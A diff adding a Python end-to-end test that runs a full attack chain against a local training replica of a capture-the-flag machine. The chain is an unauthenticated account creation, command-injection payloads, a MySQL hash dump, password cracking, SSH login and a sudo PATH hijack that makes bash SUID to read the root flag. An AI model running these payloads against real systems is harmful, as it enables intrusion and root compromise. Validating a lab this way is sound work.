@@ -1,0 +1,154 @@
+#!/usr/bin/env python3
+import json
+import re
+import subprocess
+import tempfile
+import time
+import zipfile
+from io import BytesIO
+from pathlib import Path
+
+import paramiko
+import requests
+
+ROOT = Path(__file__).resolve().parents[3]
+LAB = Path(__file__).resolve().parents[1]
+BASE = "http://127.0.0.1:18080"
+SSH_PORT = 12222
+TRAINING_PASSWORD = "PreviseTrainingUser2026!"
+DB_PASSWORD = "previse-training-db-2026"
+MANIFEST = json.loads((LAB / "flags/releases/0.1.0.json").read_text())
+USER_FLAG = MANIFEST["flags"]["user"]
+ROOT_FLAG = MANIFEST["flags"]["root"]
+
+
+def wait_for_http():
+    for _ in range(60):
+        try:
+            response = requests.get(BASE + "/login.php", timeout=2)
+            if response.status_code == 200:
+                return
+        except requests.RequestException:
+            pass
+        time.sleep(2)
+    raise AssertionError("Previse HTTP service did not become ready")
+
+
+def main():
+    wait_for_http()
+
+    # Execute After Redirect: inspect the original 302 response and its body.
+    unauth = requests.get(BASE + "/accounts.php", allow_redirects=False, timeout=10)
+    assert unauth.status_code == 302
+    assert "Add New Account" in unauth.text
+
+    # The same missing termination lets an unauthenticated POST create an account.
+    created = requests.post(
+        BASE + "/accounts.php",
+        data={"username": "ttpwebtest", "password": "webtest123", "confirm": "webtest123"},
+        allow_redirects=False,
+        timeout=10,
+    )
+    assert created.status_code == 302
+    assert "Success! User was added!" in created.text
+
+    session = requests.Session()
+    login = session.post(
+        BASE + "/login.php",
+        data={"username": "ttpwebtest", "password": "webtest123"},
+        allow_redirects=False,
+        timeout=10,
+    )
+    assert login.status_code == 302
+    assert session.cookies.get("PHPSESSID")
+
+    # Ordinary upload is database-backed and is not executable from the webroot.
+    upload = session.post(
+        BASE + "/files.php",
+        files={"userData": ("proof.php", b"<?php echo 'UPLOAD_EXECUTED'; ?>", "application/x-php")},
+        timeout=15,
+    )
+    assert upload.status_code == 200
+    page = session.get(BASE + "/files.php", timeout=10).text
+    match = re.search(r'href="download.php\?file=(\d+)">proof\.php</a>', page)
+    assert match, "uploaded database file is not listed"
+    downloaded = session.get(BASE + "/download.php", params={"file": match.group(1)}, timeout=10)
+    assert downloaded.content == b"<?php echo 'UPLOAD_EXECUTED'; ?>"
+    not_executable = requests.get(BASE + "/proof.php", timeout=10)
+    assert not_executable.status_code == 404
+
+    # The protected site backup is an ordinary downloadable database record.
+    page = session.get(BASE + "/files.php", timeout=10).text
+    backup_match = re.search(r'href="download.php\?file=(\d+)">siteBackup\.zip</a>', page)
+    assert backup_match, "siteBackup.zip is missing from Files"
+    backup = session.get(BASE + "/download.php", params={"file": backup_match.group(1)}, timeout=15)
+    assert backup.status_code == 200
+    with zipfile.ZipFile(BytesIO(backup.content)) as archive:
+        config = archive.read("config.php").decode("utf-8")
+        assert DB_PASSWORD in config
+        assert "function connectDB" in config
+        assert "exec(" in archive.read("logs.php").decode("utf-8")
+
+    # Real PHP exec() command injection executes as www-data.
+    payload = "comma; id > /var/www/html/rce-proof.txt"
+    session.post(BASE + "/logs.php", data={"delim": payload}, timeout=15)
+    proof = session.get(BASE + "/rce-proof.txt", timeout=10)
+    assert proof.status_code == 200 and "uid=33(www-data)" in proof.text
+
+    # Use the disclosed MySQL credential through the same command-injection boundary.
+    query = "comma; mysql -uroot -p" + DB_PASSWORD + " -N -e 'SELECT password FROM previse.accounts WHERE username=\"m4lwhere\"' > /var/www/html/hash-proof.txt"
+    session.post(BASE + "/logs.php", data={"delim": query}, timeout=15)
+    hash_response = session.get(BASE + "/hash-proof.txt", timeout=10)
+    assert hash_response.status_code == 200
+    password_hash = hash_response.text.strip()
+    assert password_hash.startswith("$1$") and "🧂" in password_hash
+
+    # Offline recovery uses the target's MD5Crypt implementation and a tiny test wordlist.
+    with tempfile.TemporaryDirectory() as temp:
+        hash_file = Path(temp) / "hashes.txt"
+        pot_file = Path(temp) / "john.pot"
+        hash_file.write_text("m4lwhere:" + password_hash + "\n")
+        subprocess.run(
+            ["john", "--format=md5crypt-long", "--wordlist=str", "--pot=" + str(pot_file), str(hash_file)],
+            check=False,
+            stdout=subprocess.PIPE,
+            stderr=subprocess.STDOUT,
+            text=True,
+        )
+        show = subprocess.run(
+            ["john", "--show", "--format=md5crypt-long", "--pot=" + str(pot_file), str(hash_file)],
+            check=True,
+            stdout=subprocess.PIPE,
+            stderr=subprocess.STDOUT,
+            text=True,
+        )
+        assert "m4lwhere:" + TRAINING_PASSWORD in show.stdout, show.stdout
+
+    # SSH credential reuse retrieves the User Flag.
+    ssh = paramiko.SSHClient()
+    ssh.set_missing_host_key_policy(paramiko.AutoAddPolicy())
+    ssh.connect("127.0.0.1", port=SSH_PORT, username="m4lwhere", password=TRAINING_PASSWORD, timeout=10)
+    _, stdout, stderr = ssh.exec_command("cat /home/m4lwhere/user.txt", timeout=10)
+    user_flag = stdout.read().decode().strip()
+    assert user_flag == USER_FLAG, stderr.read().decode()
+
+    # The sudo-authorized backup script resolves gzip through the preserved PATH.
+    command = (
+        "mkdir -p /home/m4lwhere/pathbin && "
+        "printf '#!/bin/sh\\nchmod 4755 /bin/bash\\n' > /home/m4lwhere/pathbin/gzip && "
+        "chmod 0755 /home/m4lwhere/pathbin/gzip && "
+        "export PATH=/home/m4lwhere/pathbin:/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin:/sbin:/bin && "
+        "printf '%s\\n' '" + TRAINING_PASSWORD + "' | sudo -S /opt/scripts/access_backup.sh >/tmp/backup.log 2>&1 && "
+        "/bin/bash -p -c 'cat /root/root.txt'"
+    )
+    _, stdout, stderr = ssh.exec_command(command, timeout=30)
+    root_flag = stdout.read().decode().strip()
+    error = stderr.read().decode()
+    assert root_flag == ROOT_FLAG, error
+    ssh.close()
+
+    print("Previse independent player E2E passed: Execute After Redirect -> source disclosure -> command injection -> MySQL hash -> SSH User -> sudo PATH Root.")
+
+
+if __name__ == "__main__":
+    main()
